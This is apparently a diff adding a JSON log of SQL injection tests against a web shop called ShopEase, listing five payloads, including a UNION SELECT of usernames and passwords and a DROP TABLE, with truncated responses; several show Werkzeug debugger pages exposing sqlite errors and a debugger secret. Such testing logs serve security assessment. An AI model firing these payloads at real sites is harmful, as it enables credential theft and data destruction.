@@ -1,0 +1,37 @@
+[
+  {
+    "payload": "' OR '1'='1",
+    "status_code": 200,
+    "response_time": 0.02,
+    "response_length": 3985,
+    "response_body": "\n<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <title>Products | ShopEase</title>\n    <link rel=\"stylesheet\" href=\"/static/css/style.css\">\n</head>\n<body>\n\n    <header class=\"site-header\">\n        <div class=\"navbar\">\n            <a href=\"/\" class=\"logo\">ShopEase<span>.</span></a>\n\n            <nav class=\"main-nav\">\n                <a href=\"/\">Home</a>\n                <a href=\"/products/search\">Products</a>\n            </nav>\n\n            <div class=\"nav-account\">\n                \n                <a href=\"/login\">Login</a>\n                <a href=\"/register\" class=\"nav-button\">Register</a>\n                \n            </div>\n        </div>\n    </header>\n\n    <main class=\"container\">\n        \n        \n        \n\n        \n\n<section class=\"catalogue-header\">\n    <span class=\"section-label\">SHOP OUR COLLECTION</span>\n    <h1>All Products</h1>\n    <p>Explore our collection and find something yo"
+  },
+  {
+    "payload": "' AND '1'='1",
+    "status_code": 200,
+    "response_time": 0.023,
+    "response_length": 1750,
+    "response_body": "\n<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <title>Products | ShopEase</title>\n    <link rel=\"stylesheet\" href=\"/static/css/style.css\">\n</head>\n<body>\n\n    <header class=\"site-header\">\n        <div class=\"navbar\">\n            <a href=\"/\" class=\"logo\">ShopEase<span>.</span></a>\n\n            <nav class=\"main-nav\">\n                <a href=\"/\">Home</a>\n                <a href=\"/products/search\">Products</a>\n            </nav>\n\n            <div class=\"nav-account\">\n                \n                <a href=\"/login\">Login</a>\n                <a href=\"/register\" class=\"nav-button\">Register</a>\n                \n            </div>\n        </div>\n    </header>\n\n    <main class=\"container\">\n        \n        \n        \n\n        \n\n<section class=\"catalogue-header\">\n    <span class=\"section-label\">SHOP OUR COLLECTION</span>\n    <h1>All Products</h1>\n    <p>Explore our collection and find something yo"
+  },
+  {
+    "payload": "' UNION SELECT username,password FROM users--",
+    "status_code": 500,
+    "response_time": 0.038,
+    "response_length": 14731,
+    "response_body": "<!doctype html>\n<html lang=en>\n  <head>\n    <title>sqlite3.OperationalError: SELECTs to the left and right of UNION do not have the same number of result columns\n // Werkzeug Debugger</title>\n    <link rel=\"stylesheet\" href=\"?__debugger__=yes&amp;cmd=resource&amp;f=style.css\">\n    <link rel=\"shortcut icon\"\n        href=\"?__debugger__=yes&amp;cmd=resource&amp;f=console.png\">\n    <script src=\"?__debugger__=yes&amp;cmd=resource&amp;f=debugger.js\"></script>\n    <script>\n      var CONSOLE_MODE = false,\n          EVALEX = true,\n          EVALEX_TRUSTED = false,\n          SECRET = \"A6POFsxa9WUYdktMyjaM\";\n    </script>\n  </head>\n  <body style=\"background-color: #fff\">\n    <div class=\"debugger\">\n<h1>sqlite3.OperationalError</h1>\n<div class=\"detail\">\n  <p class=\"errormsg\">sqlite3.OperationalError: SELECTs to the left and right of UNION do not have the same number of result columns\n</p>\n</div>\n<h2 class=\"traceback\">Traceback <em>(most recent call last)</em></h2>\n<div class=\"traceback\">\n  <h3></h3"
+  },
+  {
+    "payload": "'; DROP TABLE products;--",
+    "status_code": 500,
+    "response_time": 0.06,
+    "response_length": 14536,
+    "response_body": "<!doctype html>\n<html lang=en>\n  <head>\n    <title>sqlite3.ProgrammingError: You can only execute one statement at a time.\n // Werkzeug Debugger</title>\n    <link rel=\"stylesheet\" href=\"?__debugger__=yes&amp;cmd=resource&amp;f=style.css\">\n    <link rel=\"shortcut icon\"\n        href=\"?__debugger__=yes&amp;cmd=resource&amp;f=console.png\">\n    <script src=\"?__debugger__=yes&amp;cmd=resource&amp;f=debugger.js\"></script>\n    <script>\n      var CONSOLE_MODE = false,\n          EVALEX = true,\n          EVALEX_TRUSTED = false,\n          SECRET = \"A6POFsxa9WUYdktMyjaM\";\n    </script>\n  </head>\n  <body style=\"background-color: #fff\">\n    <div class=\"debugger\">\n<h1>sqlite3.ProgrammingError</h1>\n<div class=\"detail\">\n  <p class=\"errormsg\">sqlite3.ProgrammingError: You can only execute one statement at a time.\n</p>\n</div>\n<h2 class=\"traceback\">Traceback <em>(most recent call last)</em></h2>\n<div class=\"traceback\">\n  <h3></h3>\n  <ul><li><div class=\"frame\" id=\"frame-2033616322080\">\n  <h4>File <cite clas"
+  },
+  {
+    "payload": "' OR 1=1",
+    "status_code": 500,
+    "response_time": 0.058,
+    "response_length": 14474,
+    "response_body": "<!doctype html>\n<html lang=en>\n  <head>\n    <title>sqlite3.OperationalError: unrecognized token: &#34;&#39;&#34;\n // Werkzeug Debugger</title>\n    <link rel=\"stylesheet\" href=\"?__debugger__=yes&amp;cmd=resource&amp;f=style.css\">\n    <link rel=\"shortcut icon\"\n        href=\"?__debugger__=yes&amp;cmd=resource&amp;f=console.png\">\n    <script src=\"?__debugger__=yes&amp;cmd=resource&amp;f=debugger.js\"></script>\n    <script>\n      var CONSOLE_MODE = false,\n          EVALEX = true,\n          EVALEX_TRUSTED = false,\n          SECRET = \"A6POFsxa9WUYdktMyjaM\";\n    </script>\n  </head>\n  <body style=\"background-color: #fff\">\n    <div class=\"debugger\">\n<h1>sqlite3.OperationalError</h1>\n<div class=\"detail\">\n  <p class=\"errormsg\">sqlite3.OperationalError: unrecognized token: &#34;&#39;&#34;\n</p>\n</div>\n<h2 class=\"traceback\">Traceback <em>(most recent call last)</em></h2>\n<div class=\"traceback\">\n  <h3></h3>\n  <ul><li><div class=\"frame\" id=\"frame-2033615818240\">\n  <h4>File <cite class=\"filename\">\"C:\\Use"
+  }
+]
